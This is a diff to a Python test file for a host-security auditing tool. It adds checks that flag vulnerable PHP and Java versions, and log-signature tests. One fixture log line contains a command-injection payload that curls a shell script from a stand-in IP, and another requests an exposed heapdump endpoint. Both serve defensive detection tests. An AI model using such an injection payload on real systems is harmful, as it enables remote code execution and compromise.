@@ -22,12 +22,14 @@ from enixera_sec_bot.core.env_vault import EnvVault
 from enixera_sec_bot.core.host_audit import (
     audit_config_directory,
     evaluate_fortiweb_version_cve,
+    evaluate_java_jvm_cve,
     evaluate_k8s_version_cve,
     evaluate_nemesiis_posture,
     evaluate_nginx_version_cve,
     evaluate_openpanel_version_cve,
     evaluate_openssh_version_cve,
     evaluate_oracle_db_version_cve,
+    evaluate_php_version_cve,
     evaluate_postgres_version_cve,
     evaluate_redis_version_cve,
 )
@@ -540,12 +542,63 @@ def test_dec22_kev_enterprise_cves(tmp_path: Path) -> None:
         },
         server_profile="web-api",
     )
-    assert snap["agent"] == "enixera-sec-bot/0.5.2"
+    assert snap["agent"] == "enixera-sec-bot/0.5.3"
     snap_ids = {f["id"] for f in snap["all_findings"]}
     assert {
         "SG-CVE-2026-156530-OPENPANEL",
         "SG-CVE-2026-127507-ORACLE",
         "SG-CVE-2026-142383-FORTIWEB",
     }.issubset(snap_ids)
+
+
+def test_java_and_php_2026_cves(tmp_path: Path) -> None:
+    # 1. PHP Dec 2026 15-CVE batch + mod_php / opcache.jit escalation
+    php_vuln = evaluate_php_version_cve("PHP 8.3.37 (cli)", "opcache.jit=tracing\n", "php8_module", "lamp-01")
+    assert php_vuln and php_vuln[0]["severity"] == "critical"
+    assert evaluate_php_version_cve("PHP 8.3.38 (cli)", "opcache.jit=tracing\n", "php8_module", "lamp-01") == []
+    assert evaluate_php_version_cve("PHP 8.4.29 (cli)", "", "", "lamp-02") == []
+    assert evaluate_php_version_cve("PHP 8.1.31 (cli)", "", "", "legacy-php")
+
+    # 2. Java4Shell (CVE-2026-114938) + workaround flag
+    j_vuln = evaluate_java_jvm_cve('openjdk version "21.0.8" 2026-07-21', "", "avx512f avx2", "jvm-01")
+    assert j_vuln and j_vuln[0]["severity"] == "critical"
+    assert evaluate_java_jvm_cve('openjdk version "21.0.8"', "-XX:-UseBASE64Intrinsics", "avx512f", "jvm-01") == []
+    assert evaluate_java_jvm_cve('openjdk version "21.0.9" 2026-11-17', "", "avx512f", "jvm-01") == []
+    assert evaluate_java_jvm_cve('java version "1.8.0_461"', "", "avx512f", "jvm-8")
+    assert evaluate_java_jvm_cve('java version "1.8.0_471"', "", "avx512f", "jvm-8") == []
+
+    # 3. All 4 new Java & PHP log signatures
+    jp_log = tmp_path / "java_php_2026.log"
+    jp_log.write_text(
+        "hs_err_pid4412: SIGSEGV in Base64 decodeBlock avx512\n"
+        "GET /actuator/heapdump HTTP/1.1 200 18429912\n"
+        "apache2[91]: mod_php zend_jit segmentation fault in worker\n"
+        "php: gb18030 escapeshellarg injection ;curl http://198.51.100.4/p.sh\n",
+        encoding="utf-8",
+    )
+    hunt = scan_log_paths([str(jp_log)], enrich_catalog=False)
+    sig_ids = {f["id"] for f in hunt["findings"]}
+    assert {
+        "SG-JAVA4SHELL-BASE64-CRASH",
+        "SG-JAVA-STRUTS-SPRING-RCE",
+        "SG-PHP-MODPHP-JIT-CRASH",
+        "SG-PHP-MULTIBYTE-INJECT",
+    }.issubset(sig_ids)
+
+    # 4. Snapshot analyzer integration
+    snap = analyze_snapshot(
+        {
+            "hostname": "app-stack-23",
+            "os": "Linux",
+            "php_version": "PHP 8.4.28 (fpm-fcgi)",
+            "php_ini": "opcache.jit=1255\n",
+            "java_version": 'openjdk version "17.0.16"',
+            "cpu_flags": "avx512f",
+        },
+        server_profile="web-api",
+    )
+    assert snap["agent"] == "enixera-sec-bot/0.5.3"
+    snap_ids = {f["id"] for f in snap["all_findings"]}
+    assert {"SG-CVE-2026-151113-PHP", "SG-CVE-2026-114938-JAVA4SHELL"}.issubset(snap_ids)
 
 
